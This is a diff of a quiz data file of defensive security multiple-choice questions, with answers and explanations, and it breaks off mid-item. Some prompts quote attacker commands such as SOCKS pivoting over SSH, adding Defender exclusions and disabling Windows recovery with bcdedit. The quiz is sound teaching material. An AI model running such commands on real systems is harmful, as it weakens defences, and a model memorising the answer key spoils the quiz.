+        "Clear the user's local browser cache and cookies",
+        "Reinstall Microsoft Office on the user's laptop",
+        "Reset the user's local Windows desktop wallpaper"
       ],
-      answer: "Revoke the enterprise application's OAuth grant/consent in the identity provider",
+      answer: "Revoke the app's OAuth consent grant in your IdP",
       why: "OAuth tokens persist independently of user passwords and browser sessions until explicitly revoked in Entra ID / Google Workspace."
     },
     {
-      prompt: "Firewall logs show an internal database server attempting to open outbound SSH (port 22) connections to an external IP in Eastern Europe. What control would have prevented this?",
+      prompt: "Firewall logs show an internal database server attempting to open outbound SSH (port 22) connections to an external IP. What control would have prevented this?",
       options: [
-        "Strict egress filtering blocking unauthorized outbound connections from database subnets",
-        "Enabling pop-up blockers in Chrome",
-        "Increasing password minimum length to 14 characters",
-        "Disabling ICMP ping responses"
+        "Strict egress filtering on database server subnets",
+        "Enabling strict pop-up blockers in Chrome browsers",
+        "Increasing user password length to 16 characters",
+        "Disabling inbound ICMP echo ping responses"
       ],
-      answer: "Strict egress filtering blocking unauthorized outbound connections from database subnets",
+      answer: "Strict egress filtering on database server subnets",
       why: "Production database servers should have no direct outbound internet access."
     },
     {
-      prompt: "Security monitoring detects an attacker creating a new Active Directory user and adding it to 'Domain Admins', followed by deleting it 2 minutes later after minting a KRBTGT ticket. What persistence is this?",
+      prompt: "Security monitoring detects an attacker creating a new AD user, adding it to 'Domain Admins', and deleting it 2 minutes later after minting a KRBTGT ticket. What persistence is this?",
       options: [
-        "Golden Ticket attack",
-        "Pass-the-Cookie",
-        "DNS Sinkholing",
-        "MAC Flooding"
+        "Golden Ticket forgery using the KRBTGT hash",
+        "Browser Pass-the-Cookie session hijacking",
+        "Internal DNS sinkholing of malicious domains",
+        "Layer 2 switch MAC address table flooding"
       ],
-      answer: "Golden Ticket attack",
+      answer: "Golden Ticket forgery using the KRBTGT hash",
       why: "Compromising the KRBTGT account hash lets attackers forge arbitrary TGTs valid for years, even after temporary admin accounts are deleted."
     },
     {
-      prompt: "A web server is compromised via an unauthenticated file upload vulnerability that allowed uploading 'shell.php' into '/uploads/'. What is the permanent code-level fix?",
+      prompt: "A web server is compromised via an unauthenticated file upload flaw allowing 'shell.php' inside '/uploads/'. What is the permanent code-level fix?",
       options: [
-        "Validate file types server-side, rename files randomly, and store uploads outside web execution paths",
-        "Check the file extension using JavaScript in the browser only",
-        "Hide the '/uploads/' link from the homepage navigation",
-        "Change the upload button color"
+        "Validate server-side and block upload script execution",
+        "Validate file extensions using frontend JavaScript",
+        "Remove the upload page link from the main navbar",
+        "Change the CSS styling on the file upload button"
       ],
-      answer: "Validate file types server-side, rename files randomly, and store uploads outside web execution paths",
+      answer: "Validate server-side and block upload script execution",
       why: "Client-side checks are trivially bypassed; disabling script execution in upload directories stops web shells."
     },
     {
       prompt: "During an incident, executives demand an immediate root-cause report 15 minutes after containment begins. How should the IR lead respond?",
       options: [
-        "Provide verified facts known so far, set regular update intervals, and avoid premature speculation",
-        "Guess the most likely threat actor so executives are satisfied",
-        "Ignore executive communications until next week",
-        "Pause containment to write a 30-page formal report"
+        "Share verified facts so far and set update intervals",
+        "Speculate on the threat actor to satisfy leadership",
+        "Pause executive updates until next week's review",
+        "Halt containment work to write a 30-page report"
       ],
-      answer: "Provide verified facts known so far, set regular update intervals, and avoid premature speculation",
+      answer: "Share verified facts so far and set update intervals",
       why: "Clear, factual status updates build trust without locking the team into inaccurate early assumptions."
     },
     {
-      prompt: "An attacker exploits an XXE (XML External Entity) flaw in a legacy SOAP API endpoint to read '/etc/passwd' and AWS credentials. What parser setting fixes XXE?",
+      prompt: "An attacker exploits an XXE (XML External Entity) flaw in a legacy SOAP API endpoint to read '/etc/passwd'. What parser setting fixes XXE?",
       options: [
-        "Disable external entity resolution and DTD processing in the XML parser",
-        "Switch from HTTP to FTP",
-        "Increase the XML payload size limit to 100 MB",
-        "Enable directory indexing on Apache"
+        "Disable external entities and DTDs in XML parser",
+        "Migrate the SOAP API endpoint from HTTP to FTP",
+        "Increase the maximum XML payload size to 100 MB",
+        "Enable automatic directory indexing on Apache"
       ],
-      answer: "Disable external entity resolution and DTD processing in the XML parser",
+      answer: "Disable external entities and DTDs in XML parser",
       why: "Disabling Document Type Definitions (DTDs) completely neutralizes XXE file disclosure and SSRF."
     },
     {
-      prompt: "You find a rogue Raspberry Pi plugged into an open Ethernet jack in a conference room running Responder and capturing LLMNR/NBT-NS hashes. What network control blocks unauthorized devices on switch ports?",
+      prompt: "You find a rogue Raspberry Pi plugged into an open conference room Ethernet jack running Responder. What network control blocks unauthorized devices on switch ports?",
       options: [
         "IEEE 802.1X port-based network access control",
-        "Split-horizon DNS",
-        "NAT overload (PAT)",
-        "Port forwarding"
+        "Split-horizon internal and external DNS views",
+        "Outbound Port Address Translation (NAT overload)",
+        "Static perimeter firewall port forwarding rules"
       ],
       answer: "IEEE 802.1X port-based network access control",
       why: "802.1X authenticates devices via certificates/credentials before granting switch port network access."
@@ -1233,573 +1233,573 @@ const DATA = {
     {
       prompt: "A ransomware group exfiltrated 200 GB of data before encrypting servers. Even though you have clean offline backups and refuse to pay, what risk remains?",
       options: [
-        "Extortion / public leak of sensitive corporate or customer data",
-        "The offline backups will automatically self-destruct",
-        "Your ISP will permanently revoke your IP block",
-        "CPU clock speeds will stay throttled"
+        "Extortion and public leak of sensitive stolen data",
+        "Offline tape backups will automatically self-wipe",
+        "Your ISP will permanently revoke your IP allocation",
+        "Server CPU clock speeds will stay throttled down"
       ],
-      answer: "Extortion / public leak of sensitive corporate or customer data",
+      answer: "Extortion and public leak of sensitive stolen data",
       why: "Double-extortion attackers monetize stolen data through leak sites and regulatory pressure even when backups restore availability."
     },
     {
       prompt: "EDR alerts that 'msbuild.exe' spawned from a suspicious folder and initiated network connections. Why do attackers use msbuild.exe?",
       options: [
-        "It can compile and execute inline C# shellcode from an XML project file without touching PowerShell",
-        "It repairs corrupted Outlook PST files",
-        "It compresses Windows Event Logs",
-        "It updates GPU drivers silently"
+        "It compiles and runs inline C# payloads in memory",
+        "It repairs corrupted Microsoft Outlook PST archives",
+        "It compresses historical Windows Security logs",
+        "It silently updates workstation graphics drivers"
       ],
-      answer: "It can compile and execute inline C# shellcode from an XML project file without touching PowerShell",
+      answer: "It compiles and runs inline C# payloads in memory",
       why: "MSBuild is a trusted Microsoft binary capable of executing inline tasks directly in memory."
-    },
-    {
+    }
+    ,{
       prompt: "A SaaS application's webhook endpoint accepts unverified JSON payloads from any IP, allowing an attacker to spoof 'payment.succeeded' events. How do you secure webhooks?",
       options: [
-        "Verify cryptographic HMAC signatures on incoming webhook headers",
+        "Verify cryptographic HMAC signatures on webhook headers",
         "Change the webhook URL to use HTTP instead of HTTPS",
-        "Accept only GET requests with query strings",
-        "Disable rate limiting on the API"
+        "Accept only GET requests with plaintext query strings",
+        "Disable rate limiting rules on the public webhook API"
       ],
-      answer: "Verify cryptographic HMAC signatures on incoming webhook headers",
+      answer: "Verify cryptographic HMAC signatures on webhook headers",
       why: "Validating the shared-secret HMAC signature proves the webhook genuinely originated from the provider."
     },
     {
       prompt: "Telemetry shows an attacker using 'nltest /domain_trusts' and 'net group \"Domain Admins\" /domain' on a compromised workstation. Which MITRE ATT&CK tactic does this represent?",
       options: [
-        "Discovery",
-        "Impact",
-        "Exfiltration",
-        "Initial Access"
+        "Discovery mapping internal domain trusts and groups",
+        "Impact destroying availability of critical systems",
+        "Exfiltration transferring stolen files out of network",
+        "Initial Access breaching perimeter authentication"
       ],
-      answer: "Discovery",
+      answer: "Discovery mapping internal domain trusts and groups",
       why: "Enumerating domain trusts and privileged groups maps out the environment during the Discovery phase."
     },
     {
-      prompt: "A user's session token is stolen via an XSS vulnerability on a subdomain ('company.com') and used to hijack their account on 'company.com'. Which cookie attribute prevents JavaScript from reading session cookies?",
+      prompt: "A user's session token is stolen via an XSS vulnerability on a subdomain ('company.com') and used to hijack their account. Which cookie attribute blocks JavaScript access?",
       options: [
-        "HttpOnly",
-        "Max-Age",
-        "Path=/",
-        "Domain=.company.com"
+        "HttpOnly flag preventing client-side script access",
+        "Max-Age attribute setting cookie expiration timers",
+        "Path=/ attribute scoping cookies across all routes",
+        "Domain=.company.com sharing cookies across subdomains"
       ],
-      answer: "HttpOnly",
+      answer: "HttpOnly flag preventing client-side script access",
       why: "The 'HttpOnly' flag blocks client-side scripts (document.cookie) from accessing sensitive session cookies."
     },
     {
       prompt: "CloudTrail shows 'DeleteBucketEncryption' and 'PutBucketPolicy' followed by rapid 'GetObject' calls from an anonymous Tor exit node. What is happening?",
       options: [
-        "Automated cloud storage exposure and bulk data theft",
-        "Normal CDN edge caching",
-        "Scheduled disaster recovery failover",
-        "Cross-region read-replica syncing"
+        "Automated cloud bucket exposure and bulk data theft",
+        "Routine CDN edge caching warming up static assets",
+        "Scheduled disaster recovery failover across regions",
+        "Cross-region read-replica database synchronization"
       ],
-      answer: "Automated cloud storage exposure and bulk data theft",
+      answer: "Automated cloud bucket exposure and bulk data theft",
       why: "Making a bucket public and immediately downloading objects via Tor is active cloud data exfiltration."
     },
     {
       prompt: "An attacker gains access to a jump host and uses 'ssh -D 9050 user@jump' to route scanning tools into your internal private subnet. What technique is this?",
       options: [
-        "SOCKS proxy pivoting / tunneling",
-        "MAC address spoofing",
-        "DNS cache snooping",
-        "SYN cookie generation"
+        "SOCKS proxy pivoting tunneling traffic through host",
+        "Layer 2 MAC address spoofing on local switch ports",
+        "Remote DNS cache snooping against public resolvers",
+        "Kernel TCP SYN cookie flood protection generation"
       ],
-      answer: "SOCKS proxy pivoting / tunneling",
+      answer: "SOCKS proxy pivoting tunneling traffic through host",
       why: "SSH dynamic port forwarding (-D) creates a local SOCKS proxy to pivot traffic through a compromised host."
     },
     {
       prompt: "Your incident response team receives a threat intelligence feed containing 50 malicious IP addresses linked to an active campaign. What should you do FIRST in your SIEM?",
       options: [
-        "Run a retrospective search across historical logs to see if any internal host already communicated with them",
-        "Delete all firewall logs older than 1 hour",
-        "Email the 50 IPs to every employee",
-        "Reboot your core routers"
+        "Run a retrospective search across historical logs now",
+        "Purge all firewall logs older than the past 60 minutes",
+        "Email the raw list of 50 IPs to all company employees",
+        "Reboot all perimeter routers without saving configs"
       ],
-      answer: "Run a retrospective search across historical logs to see if any internal host already communicated with them",
+      answer: "Run a retrospective search across historical logs now",
       why: "Blocking IOCs stops future traffic, but retrospective hunting reveals whether a breach already occurred."
     },
     {
-      prompt: "A developer stores a database password inside a Docker image layer, then deletes the file in a subsequent 'RUN rm' Dockerfile instruction before pushing to Docker Hub. Is the secret safe?",
+      prompt: "A developer stores a database password inside a Docker image layer, then deletes the file in a subsequent 'RUN rm' instruction before pushing. Is the secret safe?",
       options: [
-        "No—previous image layers remain inspectable in the image history",
-        "Yes—'RUN rm' permanently wipes all prior Docker layers",
-        "Yes—Docker Hub automatically encrypts all environment variables",
-        "Only if the image is tagged 'latest'"
+        "No because prior image layers stay readable in history",
+        "Yes because RUN rm wipes all earlier image layers",
+        "Yes because registries encrypt all container layers",
+        "Only if the container image is tagged as latest"
       ],
-      answer: "No—previous image layers remain inspectable in the image history",
+      answer: "No because prior image layers stay readable in history",
       why: "Docker images are union filesystems; files deleted in later layers can still be extracted from earlier layers."
     },
     {
-      prompt: "Windows Defender logs show an attacker added 'C:\\Users\\Public' to the Windows Defender exclusion path list via PowerShell ('Add-MpPreference -ExclusionPath'). Why did they do this?",
+      prompt: "Windows Defender logs show an attacker added 'C:\\Users\\Public' to the exclusion path list via PowerShell ('Add-MpPreference -ExclusionPath'). Why did they do this?",
       options: [
-        "Impair Defenses so payloads dropped in C:\\Users\\Public are not scanned",
-        "Speed up Microsoft Excel macros for finance",
-        "Free up disk space on the C: drive",
-        "Enable Windows Sandbox mode"
+        "Impair Defenses so staged payloads evade scanning",
+        "Accelerate Microsoft Excel macro calculation speeds",
+        "Reclaim unused disk space on the system C: drive",
+        "Enable isolated Windows Sandbox virtual execution"
       ],
-      answer: "Impair Defenses so payloads dropped in C:\\Users\\Public are not scanned",
+      answer: "Impair Defenses so staged payloads evade scanning",
       why: "Adding folder exclusions blinds endpoint antivirus to malware staged in that directory."
     },
     {
-      prompt: "A web application suffers from Server-Side Request Forgery (SSRF) where users can input any URL to fetch a profile avatar. Which destination IP range MUST be blocked at the application/network layer?",
+      prompt: "A web application suffers from Server-Side Request Forgery (SSRF) where users input a URL to fetch an avatar. Which destination IP range MUST be blocked?",
       options: [
-        "Loopback (127.0.0.0/8), RFC1918 private IPs, and link-local metadata (169.254.169.254)",
-        "Public CDN IP addresses only",
-        "Root DNS servers (a.root-servers.net)",
-        "NTP pool servers"
+        "Loopback, RFC1918 private IPs, and cloud metadata IPs",
+        "Public content delivery network edge server ranges",
+        "Authoritative root DNS servers across the internet",
+        "Public Network Time Protocol synchronization pools"
       ],
-      answer: "Loopback (127.0.0.0/8), RFC1918 private IPs, and link-local metadata (169.254.169.254)",
+      answer: "Loopback, RFC1918 private IPs, and cloud metadata IPs",
       why: "Blocking internal and link-local metadata addresses prevents SSRF from pivoting into internal services or cloud credentials."
     },
     {
-      prompt: "During a tabletop exercise, your team realizes nobody knows who has legal authority to take the customer-facing production website offline during an active breach. Which IR element is missing?",
+      prompt: "During a tabletop exercise, your team realizes nobody knows who has authority to take the production website offline during a breach. Which IR element is missing?",
       options: [
-        "Defined roles, responsibilities, and escalation/decision authority in the IR Plan",
-        "A faster fiber internet connection",
-        "More SIEM disk storage",
-        "Updated antivirus definitions"
+        "Defined escalation and containment decision authority",
+        "Higher-bandwidth fiber perimeter internet circuits",
+        "Additional cold disk storage on the SIEM cluster",
+        "Updated heuristic antivirus signature definitions"
       ],
-      answer: "Defined roles, responsibilities, and escalation/decision authority in the IR Plan",
+      answer: "Defined escalation and containment decision authority",
       why: "Clear containment decision authority prevents costly hesitation during real incidents."
     },
     {
       prompt: "An attacker compromises a single-sign-on (SSO) identity provider admin account and registers a rogue SAML identity provider trust. What capability does this give them?",
       options: [
-        "Golden SAML—forging authentication assertions to access any federated SaaS app as any user",
-        "Bypassing physical badge readers at the front door",
-        "Overclocking server CPUs remotely",
-        "Decrypting hardware-backed TLS traffic on the wire"
+        "Golden SAML forging tokens for any federated app",
+        "Bypassing physical RFID badge readers at doors",
+        "Overclocking server processors remotely via BIOS",
+        "Decrypting hardware-accelerated TLS 1.3 wire traffic"
       ],
-      answer: "Golden SAML—forging authentication assertions to access any federated SaaS app as any user",
+      answer: "Golden SAML forging tokens for any federated app",
       why: "Controlling SAML signing keys or federation trusts lets attackers mint valid login tokens for any downstream SaaS application."
     },
     {
       prompt: "Sysmon logs show 'wmiprvse.exe' spawning 'cmd.exe' on 12 workstations simultaneously from an admin workstation IP. What is likely occurring?",
       options: [
-        "Lateral movement via Windows Management Instrumentation (WMI)",
-        "Normal Windows screensaver activation",
-        "User changing their desktop background",
-        "Local USB printer installation"
+        "Lateral movement via Windows Management Instrumentation",
+        "Routine Windows desktop screensaver timeout locks",
+        "Automated group policy desktop wallpaper updates",
+        "Local USB plug-and-play printer driver installation"
       ],
-      answer: "Lateral movement via Windows Management Instrumentation (WMI)",
+      answer: "Lateral movement via Windows Management Instrumentation",
       why: "'wmiprvse.exe' spawning command shells across multiple hosts indicates remote WMI execution."
     },
     {
       prompt: "A critical production server is infected with a rootkit that hooks kernel system calls. Why is cleaning files with antivirus insufficient?",
       options: [
-        "Kernel-level compromise cannot be trusted; the host must be wiped and rebuilt from clean media",
-        "Antivirus only works on Linux systems",
-        "Rootkits automatically uninstall themselves after 24 hours",
-        "Rebuilding takes longer than editing the registry manually"
+        "Kernel compromise hides artifacts requiring full rebuild",
+        "Antivirus engines only scan Linux ext4 partitions",
+        "Kernel rootkits automatically self-delete in 24 hours",
+        "Rebuilding takes longer than editing registry keys"
       ],
-      answer: "Kernel-level compromise cannot be trusted; the host must be wiped and rebuilt from clean media",
+      answer: "Kernel compromise hides artifacts requiring full rebuild",
       why: "Once kernel integrity is compromised, OS tools may lie about files and processes; full bare-metal/VM rebuild is required."
     },
     {
       prompt: "An attacker uses 'arp-scan' and sends spoofed ARP replies claiming their MAC address owns the default gateway IP. What attack is in progress?",
       options: [
-        "ARP Spoofing / On-Path (Man-in-the-Middle) interception",
-        "DNS Amplification DDoS",
-        "SQL Injection",
-        "Kerberoasting"
+        "ARP Spoofing for On-Path traffic interception",
+        "Volumetric DNS amplification denial of service",
+        "Boolean-based SQL Injection against login forms",
+        "Active Directory Kerberoasting ticket extraction"
       ],
-      answer: "ARP Spoofing / On-Path (Man-in-the-Middle) interception",
+      answer: "ARP Spoofing for On-Path traffic interception",
       why: "Poisoning local ARP caches redirects LAN traffic through the attacker's machine."
     },
     {
-      prompt: "You discover a hardcoded Stripe secret key ('sk_live_...') inside a public mobile app APK file. Beyond rotating the key immediately, how should mobile apps interact with paid APIs?",
+      prompt: "You discover a hardcoded Stripe secret key ('sk_live_...') inside a public mobile app APK file. Beyond rotating the key, how should mobile apps call paid APIs?",
       options: [
-        "Route requests through a backend API server that holds secrets securely",
-        "Base64-encode the secret key inside the mobile app",
-        "Split the key across two variables in the mobile code",
-        "Rename the variable from 'STRIPE_KEY' to 'TEMP_VAR'"
+        "Proxy requests through an authenticated backend API",
+        "Base64-encode the secret key inside mobile assets",
+        "Split the secret string across two separate files",
+        "Rename the constant variable from KEY to TEMP_ID"
       ],
-      answer: "Route requests through a backend API server that holds secrets securely",
+      answer: "Proxy requests through an authenticated backend API",
       why: "Anything shipped inside a client binary (APK/IPA/JS) can be decompiled and extracted."
     },
     {
-      prompt: "A user reports their mouse cursor moving on its own and opening banking tabs while they are away from their desk, though no malware is found by AV. What should you check?",
+      prompt: "A user reports their mouse cursor moving on its own and opening banking tabs while away from their desk, though AV finds no malware. What should you check?",
       options: [
-        "Legitimate remote monitoring/management (RMM) tools like AnyDesk, ScreenConnect, or TeamViewer",
-        "Monitor refresh rate settings",
-        "HDMI cable shielding",
-        "Keyboard battery level"
+        "Legitimate RMM tools like AnyDesk or ScreenConnect",
+        "Workstation display refresh rate and DPI settings",
+        "External HDMI monitor cable electromagnetic shielding",
+        "Wireless Bluetooth mouse battery charge percentage"
       ],
-      answer: "Legitimate remote monitoring/management (RMM) tools like AnyDesk, ScreenConnect, or TeamViewer",
+      answer: "Legitimate RMM tools like AnyDesk or ScreenConnect",
       why: "Threat actors increasingly install legitimate signed RMM software to maintain interactive GUI access without triggering AV."
     },
     {
       prompt: "An organization's password reset endpoint allows unlimited requests and returns 'Email sent' for valid accounts vs. 'User not found' for invalid ones. What flaw is this?",
       options: [
-        "Account / Username Enumeration",
-        "Buffer Overflow",
-        "Race Condition",
-        "Clickjacking"
+        "Account and username enumeration vulnerability",
+        "Stack-based memory buffer overflow condition",
+        "Multi-threaded database write race condition",
+        "Cross-origin iframe UI redressing clickjacking"
       ],
-      answer: "Account / Username Enumeration",
+      answer: "Account and username enumeration vulnerability",
       why: "Different responses allow attackers to harvest valid employee email addresses for targeted phishing."
     },
     {
-      prompt: "A compromised Linux host has an active reverse shell to '203.0.113.19:9001', but the binary on disk was already deleted by the attacker ('(deleted)' in /proc/PID/exe). How can you recover the malware sample?",
+      prompt: "A compromised Linux host has an active reverse shell to '203.0.113.19:9001', but the binary on disk was deleted ('(deleted)' in /proc/PID/exe). How can you recover it?",
       options: [
-        "Copy the binary directly from '/proc/<PID>/exe' while the process is still running",
-        "Reboot the server immediately",
-        "Run 'apt update' to restore deleted binaries",
-        "Inspect '/etc/fstab'"
+        "Copy the binary directly from /proc/<PID>/exe now",
+        "Reboot the Linux server immediately to flush RAM",
+        "Run apt update to restore deleted system files",
+        "Inspect mount entries inside the /etc/fstab file"
       ],
-      answer: "Copy the binary directly from '/proc/<PID>/exe' while the process is still running",
+      answer: "Copy the binary directly from /proc/<PID>/exe now",
       why: "Linux keeps the inode open in memory as long as the process runs, allowing forensic recovery via '/proc/<PID>/exe'."
     },
     {
       prompt: "Your SOC receives an alert that a user's MFA push was approved after 18 rapid consecutive denied pushes at 2:15 AM. What attack succeeded?",
       options: [
-        "MFA Fatigue / Push Bombing",
-        "SIM Swapping",
-        "Pass-the-Ticket",
-        "BGP Hijacking"
+        "MFA Fatigue push bombing social engineering",
+        "Carrier SIM swapping mobile number hijack",
+        "Kerberos Pass-the-Ticket lateral authentication",
+        "Upstream ISP BGP routing table hijacking"
       ],
-      answer: "MFA Fatigue / Push Bombing",
+      answer: "MFA Fatigue push bombing social engineering",
       why: "Flooding a user's phone with push notifications until they tap 'Approve' out of frustration or confusion is MFA fatigue."
     },
     {
       prompt: "Which mitigation directly stops MFA Fatigue / Push Bombing attacks?",
       options: [
-        "Enforcing FIDO2/WebAuthn passkeys or number-matching MFA prompts",
-        "Reducing password expiration from 90 days to 60 days",
-        "Hiding the company's VPN login portal URL",
-        "Disabling VPN split-tunneling"
+        "Enforcing FIDO2 passkeys or number-matching MFA",
+        "Shortening password rotation from 90 to 60 days",
+        "Hiding the company VPN login URL from search",
+        "Disabling VPN split-tunnel routing on laptops"
       ],
-      answer: "Enforcing FIDO2/WebAuthn passkeys or number-matching MFA prompts",
+      answer: "Enforcing FIDO2 passkeys or number-matching MFA",
       why: "Phishing-resistant FIDO2/passkeys and number matching prevent blind one-tap push approvals."
     },
     {
       prompt: "An attacker exploits a deserialization flaw in a Java application server to achieve Remote Code Execution (RCE). What is the safest architectural fix?",
       options: [
-        "Avoid deserializing untrusted data; use safe data formats like JSON with strict schema validation",
-        "Compress serialized Java objects with GZIP",
-        "Increase JVM heap memory",
-        "Change the HTTP Server header string"
+        "Avoid untrusted deserialization and use strict JSON",
+        "Compress serialized Java byte streams with GZIP",
+        "Increase maximum JVM heap memory allocation size",
+        "Modify the HTTP response Server banner string"
       ],
-      answer: "Avoid deserializing untrusted data; use safe data formats like JSON with strict schema validation",
+      answer: "Avoid untrusted deserialization and use strict JSON",
       why: "Native binary deserialization of untrusted inputs allows gadget-chain code execution."
     },
     {
       prompt: "During an investigation, you find an attacker modified Windows registry key 'HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run'. What is their goal?",
       options: [
-        "Persistence across user logons",
-        "Disabling Windows Firewall logging",
-        "Flushing the local DNS resolver cache",
-        "Changing the system timezone"
+        "Establishing persistence across user system logons",
+        "Disabling Windows Defender Firewall packet logs",
+        "Flushing the local workstation DNS resolver cache",
+        "Updating the operating system regional timezone"
       ],
-      answer: "Persistence across user logons",
+      answer: "Establishing persistence across user system logons",
       why: "Entries under the CurrentVersion\\Run registry key execute automatically whenever a user logs in."
     },
     {
       prompt: "A cloud security posture tool flags an RDS database snapshot shared publicly ('all' AWS accounts). What happens if an attacker copies that snapshot?",
       options: [
-        "They can restore it into their own AWS account and read the entire database",
-        "Nothing—snapshots are read-only metadata without table rows",
+        "They can restore it and read the full database",
+        "Nothing because snapshots exclude table row data",
         "AWS automatically blocks cross-account restores",
-        "It only exposes table column names"
+        "It only reveals empty database schema headers"
       ],
-      answer: "They can restore it into their own AWS account and read the entire database",
+      answer: "They can restore it and read the full database",
       why: "A public unencrypted RDS snapshot lets anyone spin up a clone of your database in minutes."
     },
     {
       prompt: "An attacker compromises a VPN concentrator and steals active session cookies from memory, bypassing MFA. What must you do after patching the appliance?",
       options: [
-        "Invalidate all active VPN sessions, rotate signing/encryption secrets, and force re-authentication",
-        "Only restart the web UI front-end",
-        "Ask users to clear their browser history",
-        "Disable split DNS"
+        "Invalidate all sessions and rotate signing secrets",
+        "Restart only the administrative web UI service",
+        "Ask remote staff to clear local browser history",
+        "Disable split-horizon DNS on the VPN profile"
       ],
-      answer: "Invalidate all active VPN sessions, rotate signing/encryption secrets, and force re-authentication",
+      answer: "Invalidate all sessions and rotate signing secrets",
       why: "Stolen session tokens remain valid until server-side session state and signing keys are rotated."
     },
     {
-      prompt: "You notice a spike in HTTP 429 (Too Many Requests) responses on your search API, followed by HTTP 200 responses from rotating residential proxy IPs scraping your entire product catalog. What defense helps?",
+      prompt: "You notice a spike in HTTP 429 responses on your search API, followed by HTTP 200 responses from rotating residential proxy IPs scraping your catalog. What defense helps?",
       options: [
-        "Bot management, behavioral rate-limiting, and API authentication tokens",
-        "Disabling TLS 1.3",
-        "Turning off WAF logging",
-        "Increasing database connection timeouts"
+        "Bot management, behavioral limits, and API auth",
+        "Disabling TLS 1.3 cipher suites on load balancers",
+        "Turning off Web Application Firewall access logs",
+        "Increasing backend database connection timeouts"
       ],
-      answer: "Bot management, behavioral rate-limiting, and API authentication tokens",
+      answer: "Bot management, behavioral limits, and API auth",
       why: "IP-only rate limits fail against distributed residential proxies; token/behavioral controls are needed."
     },
     {
       prompt: "A Windows workstation's hosts file ('C:\\Windows\\System32\\drivers\\etc\\hosts') was modified to point 'microsoftonline.com' to '198.51.100.210'. What is the effect?",
       options: [
-        "Local DNS hijacking redirecting Microsoft 365 logins to an attacker's server",
-        "Faster Office 365 single sign-on",
-        "Automatic blocking of all phishing sites",
-        "Enabling split-tunnel VPN routing"
+        "Local DNS hijacking to a credential harvester",
+        "Faster Office 365 single sign-on authentication",
+        "Automatic blocking of malicious phishing domains",
+        "Enabling split-tunnel VPN routing for cloud apps"
       ],
-      answer: "Local DNS hijacking redirecting Microsoft 365 logins to an attacker's server",
+      answer: "Local DNS hijacking to a credential harvester",
       why: "The local hosts file overrides DNS resolution, silently sending users to a credential harvester."
     },
     {
       prompt: "A security analyst finds 'vssadmin.exe', 'wbadmin.exe', and 'bcdedit.exe' executed in rapid succession on a file server. What does 'bcdedit /set {default} recoveryenabled no' do?",
       options: [
-        "Disables Windows automatic startup repair to hinder ransomware recovery",
-        "Enables faster boot times for SSDs",
-        "Backs up the Master Boot Record",
-        "Installs Hyper-V virtualization"
+        "Disables Windows startup repair to block recovery",
+        "Accelerates cold boot times on NVMe SSD drives",
+        "Creates a clean backup of the Master Boot Record",
+        "Enables hardware-assisted Hyper-V virtualization"
       ],
-      answer: "Disables Windows automatic startup repair to hinder ransomware recovery",
+      answer: "Disables Windows startup repair to block recovery",
       why: "Ransomware disables Windows Recovery Environment (WinRE) so administrators cannot easily boot into repair tools."
     },
     {
-      prompt: "An attacker exploits a GraphQL API by sending deeply nested circular queries ('user { friends { friends { friends ... } } }') that crash the server's CPU. What attack is this?",
+      prompt: "An attacker exploits a GraphQL API by sending deeply nested circular queries ('user { friends { friends { friends ... } } }') that crash CPU. What attack is this?",
       options: [
-        "Application-layer Denial of Service (GraphQL query depth abuse)",
-        "SQL Injection",
-        "ARP Spoofing",
-        "Cross-Site Scripting"
+        "Application-layer DoS via GraphQL query depth",
+        "Classic UNION-based SQL Injection data dump",
+        "Local subnet ARP cache poisoning interception",
+        "Reflected Cross-Site Scripting cookie theft"
       ],
-      answer: "Application-layer Denial of Service (GraphQL query depth abuse)",
+      answer: "Application-layer DoS via GraphQL query depth",
       why: "Unbounded nested GraphQL queries cause exponential backend database lookups and CPU exhaustion."
     },
     {
       prompt: "After a phishing incident, you need to purge the malicious email from all 1,200 employee mailboxes immediately. Which capability performs this?",
       options: [
-        "Email security / M365 Content Search & Purge (SOAR remediation playbook)",
-        "Flushing local DNS caches via Group Policy",
-        "Rebooting the DHCP server",
-        "Disabling port 443 on the perimeter firewall"
+        "Email Content Search and Purge remediation playbook",
+        "Flushing local DNS caches via Windows Group Policy",
+        "Rebooting the internal DHCP IP address server",
+        "Blocking outbound TCP port 443 at the perimeter"
       ],
-      answer: "Email security / M365 Content Search & Purge (SOAR remediation playbook)",
+      answer: "Email Content Search and Purge remediation playbook",
       why: "Clawing back delivered phishing messages across all mailboxes prevents additional users from clicking."
     },
     {
       prompt: "A developer accidentally commits an SSH private key ('id_rsa') to a private repository that 40 contractors have read access to. What is the proper remediation?",
       options: [
-        "Generate a new SSH keypair, replace the public key on target servers, and revoke the old key",
-        "Delete the file in a new commit and leave the old key active on servers",
-        "Ask the 40 contractors not to look at the commit history",
-        "Rename 'id_rsa' to 'notes.txt'"
+        "Generate a new SSH keypair and revoke the old key",
+        "Delete the file in a new commit and keep old key",
+        "Ask the 40 contractors not to inspect Git history",
+        "Rename the private key file from id_rsa to notes"
       ],
-      answer: "Generate a new SSH keypair, replace the public key on target servers, and revoke the old key",
+      answer: "Generate a new SSH keypair and revoke the old key",
       why: "Once a private key is exposed in Git history, it must be treated as compromised and rotated everywhere."
     },
     {
       prompt: "IDS alerts show outbound ICMP Echo Request packets from an internal host containing 1,400-byte payloads of encrypted data instead of standard ping padding. What is this?",
       options: [
-        "ICMP tunneling / covert data exfiltration",
-        "Normal path MTU discovery",
-        "Windows Update peer-to-peer delivery",
-        "ARP broadcast storm"
+        "Covert ICMP tunneling for data exfiltration",
+        "Standard network path MTU discovery probing",
+        "Windows Update peer-to-peer delivery packets",
+        "Local VLAN ARP broadcast storm congestion"
       ],
-      answer: "ICMP tunneling / covert data exfiltration",
+      answer: "Covert ICMP tunneling for data exfiltration",
       why: "Encoding data inside ICMP ping payloads bypasses firewalls that allow outbound pings."
     },
     {
-      prompt: "An attacker gains access to a Kubernetes cluster and reads Secrets across all namespaces using a compromised service account token. How should Kubernetes Secrets be hardened?",
+      prompt: "An attacker gains access to a Kubernetes cluster and reads Secrets across namespaces using a compromised service account token. How should Kubernetes Secrets be hardened?",
       options: [
-        "Enforce strict RBAC least privilege, encrypt Secrets at rest with KMS, and use external secret managers",
-        "Store secrets in plain text inside ConfigMaps instead",
-        "Grant 'cluster-admin' to all default service accounts",
-        "Disable TLS on the kube-apiserver"
+        "Enforce strict RBAC, KMS encryption, and vaults",
+        "Store credentials in plaintext inside ConfigMaps",
+        "Grant cluster-admin to default service accounts",
+        "Disable TLS encryption on the kube-apiserver"
       ],
-      answer: "Enforce strict RBAC least privilege, encrypt Secrets at rest with KMS, and use external secret managers",
